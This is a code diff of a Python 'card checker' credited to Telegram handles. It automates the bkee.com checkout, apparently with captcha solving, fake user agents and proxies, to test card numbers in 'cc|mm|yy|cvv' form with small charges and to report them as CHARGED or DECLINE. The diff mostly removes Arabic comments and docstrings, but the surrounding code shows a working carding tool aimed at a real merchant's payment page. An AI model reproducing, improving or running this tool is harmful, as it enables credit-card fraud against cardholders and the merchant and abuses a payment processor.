@@ -1,7 +1,7 @@
 """
 ╔══════════════════════════════════════════════════════════════════════╗
 ║  BKEE / CYBERSOURCE CHECKER — 𝙊𝘽𝙀𝙄𝘿𝘼 ☠                              ║
-║  المطور: @VT_TS  |  القناة: @Obeidachkbot                                  ║
+║  المطور: @VT_TS  |  القناة: @Obeidachkbot                            ║
 ║  © جميع الحقوق محفوظة                                                ║
 ╚══════════════════════════════════════════════════════════════════════╝
 
@@ -45,7 +45,7 @@ LINK = "https://www.bkee.com"
 PRODUCT_URL = "https://www.bkee.com/200ax-5-8.html"
 TARGET_URL = "https://www.bkee.com/checkout/#payment"
 
-# ─────────────────── دالة الفحص ───────────────────
+
 class BkeeCharger:
     def __init__(self):
         self.fa = Faker()
@@ -59,10 +59,6 @@ class BkeeCharger:
         return solution["gRecaptchaResponse"]
 
     def charge(self, card: str, am: str, proxy: Dict = None) -> str:
-        """
-        فحص بطاقة عبر Bkee/Cybersource.
-        يعيد: 'ACCEPT ...' أو 'DECLINE ...' أو 'ERROR ...'
-        """
         proxy = proxy or {}
         try:
             fua = self.fa.user_agent()
@@ -113,9 +109,8 @@ class BkeeCharger:
 
                 if cart_form:
                     cart_action = cart_form.get('action', PRODUCT_URL)
-                    form_inputs = cart_form.find_all('input')
                     cart_data = {}
-                    for inp in form_inputs:
+                    for inp in cart_form.find_all('input'):
                         iname = inp.get('name')
                         ivalue = inp.get('value', '')
                         if iname:
@@ -141,9 +136,8 @@ class BkeeCharger:
                     checkout_form = checkout_btn.find_parent('form')
                     if checkout_form:
                         ch_action = checkout_form.get('action', 'https://www.bkee.com/checkout/')
-                        ch_inputs = checkout_form.find_all('input')
                         ch_data = {}
-                        for inp in ch_inputs:
+                        for inp in checkout_form.find_all('input'):
                             cname = inp.get('name')
                             cval = inp.get('value', '')
                             if cname:
@@ -305,17 +299,10 @@ class BkeeCharger:
             return f'ERROR: {type(e).__name__}'
 
 
-# ─────────────────── instance عالمي ───────────────────
 _charger = None
 
 
 def check_card(card: str, amount: str = "10", proxy: Optional[str] = None) -> str:
-    """
-    فحص بطاقة عبر Bkee/Cybersource.
-    - card: card|mm|yy|cvv
-    - amount: المبلغ (افتراضي 10)
-    - proxy: بروكسي اختياري
-    """
     global _charger
     if _charger is None:
         _charger = BkeeCharger()
@@ -326,7 +313,6 @@ def check_card(card: str, amount: str = "10", proxy: Optional[str] = None) -> st
 
 
 def classify(result: str) -> Tuple[str, str]:
-    """تصنيف النتيجة → (status, icon)."""
     low = (result or "").lower()
     if "accept" in low:
         return "CHARGED", "✅"
@@ -337,7 +323,6 @@ def classify(result: str) -> Tuple[str, str]:
     return "UNKNOWN", "❓"
 
 
-# ─────────────────── CLI للاختبار ───────────────────
 if __name__ == "__main__":
     print(f"\n{'=' * 60}\n  {BKEE_CREDIT}\n{'=' * 60}")
     card = input("💳 Card (cc|mm|yy|cvv): ").strip()
